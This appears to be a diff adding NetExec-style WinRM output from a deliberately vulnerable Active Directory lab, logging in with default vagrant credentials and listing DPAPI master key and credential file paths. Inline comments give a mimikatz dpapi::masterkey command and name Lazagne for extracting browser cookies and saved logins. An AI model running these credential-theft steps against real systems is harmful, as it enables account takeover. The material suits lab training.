@@ -1,0 +1,15 @@
+WINRM                    192.168.56.22   5985   CASTELBLACK      [*] Windows 10 / Server 2019 Build 17763 (name:CASTELBLACK) (domain:north.sevenkingdoms.local) 
+WINRM                    192.168.56.22   5985   CASTELBLACK      [+] CASTELBLACK\vagrant:vagrant (Pwn3d!)
+WINRM                    192.168.56.22   5985   CASTELBLACK      [+] Executed command (shell type: powershell)
+WINRM                    192.168.56.22   5985   CASTELBLACK          C:\Users\vagrant\AppData\Roaming\Microsoft\Protect\S-1-5-21-1419148679-1750450379-2898965930-1000
+WINRM                    192.168.56.22   5985   CASTELBLACK          C:\Users\vagrant\AppData\Roaming\Microsoft\Protect\CREDHIST
+WINRM                    192.168.56.22   5985   CASTELBLACK          C:\Users\vagrant\AppData\Roaming\Microsoft\Protect\S-1-5-21-1419148679-1750450379-2898965930-1000\53a12eb6-cca2-4ada-99a6-b6f884185b29
+WINRM                    192.168.56.22   5985   CASTELBLACK          C:\Users\vagrant\AppData\Roaming\Microsoft\Protect\S-1-5-21-1419148679-1750450379-2898965930-1000\97f7c1d1-f5c8-4f94-9db2-3d799beedae9
+WINRM                    192.168.56.22   5985   CASTELBLACK          C:\Users\vagrant\AppData\Roaming\Microsoft\Protect\S-1-5-21-1419148679-1750450379-2898965930-1000\Preferred
+WINRM                    192.168.56.22   5985   CASTELBLACK          C:\Users\vagrant\AppData\Local\Microsoft\Credentials\DFBE70A7E5CC19A398EBF1B96859CE5D
+WINRM                    192.168.56.22   5985   CASTELBLACK      # DPAPI decryption - requires the user's password OR the user's NTLM hash OR system-level access:
+WINRM                    192.168.56.22   5985   CASTELBLACK      #   mimikatz dpapi::masterkey /in:<master-key> /password:<user-password>"
+WINRM                    192.168.56.22   5985   CASTELBLACK      
+WINRM                    192.168.56.22   5985   CASTELBLACK      #
+WINRM                    192.168.56.22   5985   CASTELBLACK      # Chrome / Edge cookies + saved logins use AES-GCM with a DPAPI-wrapped key in 'Local State'.
+WINRM                    192.168.56.22   5985   CASTELBLACK      # Lazagne automates the full chain - run as the user. NEVER as SYSTEM (different DPAPI scope).
